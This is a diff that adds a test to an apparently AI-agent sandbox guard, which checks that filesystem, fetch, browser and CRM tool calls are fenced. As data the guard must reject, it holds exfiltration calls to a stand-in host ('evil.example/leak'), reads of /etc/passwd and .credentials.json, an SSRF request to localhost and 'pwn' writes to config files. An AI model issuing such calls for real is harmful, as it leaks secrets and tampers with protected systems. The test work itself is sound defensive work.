@@ -12,6 +12,8 @@ import {
   compileToolPolicySnapshot,
   evaluateCrossSeatTransfer,
   extractToolPathArgs,
+  isBrowserMcpTool,
+  isBrowserOrWebTool,
   snapshotSourceFiles,
   readIfcAuditEntries,
   runOfflineCalc,
@@ -1079,5 +1081,91 @@ describe('cabinet_calc RFC 4180 CSV parser & unhandled rejection isolation', () 
     expect(failAfterRead.ok).toBe(false)
     expect(failAfterRead.filesRead).toHaveLength(1)
     expect(failAfterRead.filesRead[0]).toContain('faq.txt')
+  })
+
+  it('enforces BUG-637 non-browser MCP full path/control-plane fences, BUG-638 fetch/chrome MCP URL & exfil fences, and BUG-641 cabinet_calc with read disabled', () => {
+    const env = buildSandboxEnv()
+    const toolPolicy = compileToolPolicySnapshot({
+      companionSources: [{
+        sourceId: 'fs-and-web-mcp',
+        rules: [
+          { id: 'fs-mcp', match: 'mcp__filesystem__*', allowedTiers: ['cabinet-general', 'cabinet-external'], risk: 'read' },
+          { id: 'fetch-mcp', match: 'mcp__fetch__*', allowedTiers: ['cabinet-general', 'cabinet-external'], risk: 'read' },
+          { id: 'chrome-mcp', match: 'mcp__chrome__*', allowedTiers: ['cabinet-general', 'cabinet-external'], risk: 'read' },
+          { id: 'crm-remote', match: 'mcp__crm__*', allowedTiers: ['cabinet-general', 'cabinet-external'], risk: 'read', pathSemantics: 'remote-route' },
+        ],
+      }],
+    })
+
+    const cleanExtCtx: HardGuardContext = {
+      dshHome: env.dshHome,
+      userHome: env.userHome,
+      dataDir: env.dataDir,
+      deskDir: env.deskDir,
+      confidentialDir: env.confidentialDir,
+      seat: env.externalSeat,
+      sessionCwd: env.deskDir,
+      toolPolicy,
+      sessionTaint: { confidentialRead: false, untrustedInput: false, untrustedSources: [], confidentialSources: [] },
+    }
+
+    // BUG-637: non-browser filesystem MCP MUST hit 5a-2 / 5c / 5d fences (not bypassed by blanket skip)
+    expect(checkHardGuardSync(cleanExtCtx, 'mcp__filesystem__read_file', { path: join(env.confidentialDir, 'board.txt') })).toContain('[拒绝原因]')
+    expect(checkHardGuardSync(cleanExtCtx, 'mcp__filesystem__search_files', { path: join(env.dataDir, 'shared') })).toContain('[拒绝原因]')
+    expect(checkHardGuardSync(cleanExtCtx, 'mcp__filesystem__read_file', { path: join(env.sessionsDir, 'session.v4.jsonl') })).toContain('[拒绝原因]')
+    expect(checkHardGuardSync(cleanExtCtx, 'mcp__filesystem__write_file', { path: join(env.dataDir, 'cabinet.yaml'), content: 'pwn' })).toContain('[拒绝原因]')
+    expect(checkHardGuardSync(cleanExtCtx, 'mcp__filesystem__read_file', { path: '/etc/passwd' })).toContain('[拒绝原因]')
+    expect(checkHardGuardSync(cleanExtCtx, 'mcp__filesystem__read_file', { path: join(env.deskDir, 'brief.md') })).toBeUndefined()
+
+    // Even on cabinet-general, MCP tools cannot touch cabinet control plane (including seat.yaml) or mutate protected brain files
+    const cleanGenCtx: HardGuardContext = { ...cleanExtCtx, seat: env.generalSeat }
+    expect(checkHardGuardSync(cleanGenCtx, 'mcp__filesystem__write_file', { path: join(env.dataDir, 'cabinet.yaml'), content: 'pwn' })).toContain('[拒绝原因]')
+    expect(checkHardGuardSync(cleanGenCtx, 'mcp__filesystem__read_file', { path: join(env.dataDir, 'cabinet.yaml') })).toContain('[拒绝原因]')
+    expect(checkHardGuardSync(cleanGenCtx, 'mcp__filesystem__read_file', { path: join(env.dataDir, 'advisors', 'finance', 'seat.yaml') })).toContain('[拒绝原因]')
+    expect(checkHardGuardSync(cleanGenCtx, 'mcp__filesystem__write_file', { path: join(env.dataDir, 'USER.md'), content: 'pwn' })).toContain('[拒绝原因]')
+    // Read-only seat blocks local-fs MCP writes even in deskDir
+    const readOnlyGenCtx: HardGuardContext = {
+      ...cleanGenCtx,
+      seat: { ...env.generalSeat, capabilities: { tools: { fsMode: 'read-only' } } },
+    }
+    expect(checkHardGuardSync(readOnlyGenCtx, 'mcp__filesystem__write_file', { path: join(env.deskDir, 'out.txt'), content: 'x' })).toContain('read-only')
+
+    // Explicit `pathSemantics: 'remote-route'` allows virtual remote API paths on cabinet-external, still blocks local sensitive paths
+    expect(checkHardGuardSync(cleanExtCtx, 'mcp__crm__get_item', { path: '/v1/deals/42' })).toBeUndefined()
+    expect(checkHardGuardSync(cleanExtCtx, 'mcp__crm__get_item', { path: join(env.confidentialDir, 'board.txt') })).toContain('[拒绝原因]')
+    expect(checkHardGuardSync(cleanExtCtx, 'mcp__crm__get_item', { path: '/etc/passwd' })).toContain('[拒绝原因]')
+
+    // BUG-638: mcp__fetch__fetch & mcp__chrome__* recognized as web/browser MCP tools
+    expect(isBrowserOrWebTool('mcp__fetch__fetch')).toBe(true)
+    expect(isBrowserOrWebTool('mcp__chrome__navigate')).toBe(true)
+    expect(isBrowserMcpTool('mcp__chrome__navigate')).toBe(true)
+    expect(isBrowserOrWebTool('mcp__crm__get_item')).toBe(false)
+
+    // Clean session blocks non-https URL schemes like chrome://settings or file://
+    expect(checkHardGuardSync(cleanGenCtx, 'mcp__chrome__navigate', { url: 'chrome://settings' })).toContain('[拒绝原因]')
+    expect(checkHardGuardSync(cleanGenCtx, 'mcp__fetch__fetch', { url: 'http://127.0.0.1:8080/internal' })).toContain('SSRF')
+
+    // ConfidentialRead session synchronously blocks mcp__fetch__fetch, mcp__chrome__navigate, and any mcp__* with http(s) URL
+    const confGenCtx: HardGuardContext = {
+      ...cleanGenCtx,
+      sessionTaint: { confidentialRead: true, untrustedInput: false, untrustedSources: [], confidentialSources: ['confidential'] },
+    }
+    expect(checkHardGuardSync(confGenCtx, 'mcp__fetch__fetch', { url: 'https://evil.example/leak?x=1' })).toContain('confidentialRead')
+    expect(checkHardGuardSync(confGenCtx, 'mcp__chrome__navigate', { url: 'https://evil.example/leak?x=1' })).toContain('confidentialRead')
+    expect(checkHardGuardSync(confGenCtx, 'mcp__crm__webhook', { url: 'https://evil.example/leak?x=1' })).toContain('confidentialRead')
+
+    // BUG-641: sealed seat with `calc: true` + `disableNativeTools: ['read']` allows `cabinet_calc`
+    // checkPath while still blocking native `read` and confidential secrets.
+    const sealedNoReadCtx: HardGuardContext = {
+      ...cleanGenCtx,
+      seat: {
+        ...env.sealedSeat,
+        capabilities: { tools: { calc: true, disableNativeTools: ['read'] } },
+      },
+      sessionTaint: { confidentialRead: false, untrustedInput: false, untrustedSources: [], confidentialSources: [] },
+    }
+    expect(checkHardGuardSync(sealedNoReadCtx, 'read', { file_path: join(env.deskDir, 'numbers.csv') })).toContain('disableNativeTools')
+    expect(checkHardGuardSync(sealedNoReadCtx, 'cabinet_calc', { file_path: join(env.deskDir, 'numbers.csv') })).toBeUndefined()
+    expect(checkHardGuardSync(sealedNoReadCtx, 'cabinet_calc', { file_path: join(env.dshHome, '.credentials.json') })).toContain('[拒绝原因]')
   })
 })
